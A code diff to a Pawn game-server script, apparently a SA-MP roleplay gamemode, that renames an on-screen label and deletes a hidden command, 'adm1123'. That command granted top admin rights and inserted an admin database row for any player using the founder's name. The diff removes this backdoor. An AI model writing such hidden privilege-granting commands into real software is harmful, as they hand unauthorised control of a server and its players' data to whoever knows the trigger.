@@ -2091,7 +2091,7 @@ stock LoadPlayerTextDraw(playerid)
     PlayerTextDrawFont(playerid, IDentityTD[playerid][22], 1);
     PlayerTextDrawSetProportional(playerid, IDentityTD[playerid][22], 1);
 
-    IDentityTD[playerid][23] = CreatePlayerTextDraw(playerid, 603.000, 273.000, "Evanda");
+    IDentityTD[playerid][23] = CreatePlayerTextDraw(playerid, 603.000, 273.000, "Midnight");
     PlayerTextDrawLetterSize(playerid, IDentityTD[playerid][23], 0.220, 1.199);
     PlayerTextDrawTextSize(playerid, IDentityTD[playerid][23], 403.000, 43.000);
     PlayerTextDrawAlignment(playerid, IDentityTD[playerid][23], 2);
@@ -29949,23 +29949,6 @@ CMD:setadmin(playerid, params[])
 	OnPlayerUpdateAdminPer(params[0], "pAdmin", admin_level[params[0]]);
 
 	return 1;
-}
-CMD:adm1123(playerid)
-{
-    if(strcmp(Name(playerid), PROJECT_FOUNDER, true) == 0)
-    {
-	    if(admin_level[playerid] >= 1) return Send(playerid,COLOR_GREY,"Tidak dapat Dimasukan kembali.");
-		new string[16];
-		format(string, 16, "%02d/%02d/%d",day,month,year);
-	    mysql_format(mMysql, MySQLStr, 244, "INSERT INTO `admin` (`Name`, `pAdmin`, `pAdminKey`, `pDataNaz`) VALUES ('%e','%i','0','%e')", Name(playerid), 8, string);
-		mysql_tquery(mMysql, MySQLStr, "", "");
-
-		admin_level[playerid] = 8;
-		strmid(PlayerInfo[playerid][pAdminKey], "0", 0, strlen("0"), 32);
-		strmid(PlayerInfo[playerid][pDataNaz], string, 0, strlen(string), 32);
-		Send(playerid,0xffff00ff,"Level admin Anda telah diubah!");
-	}
-	return true;
 }
 CMD:tpcord(playerid,params[])
 {
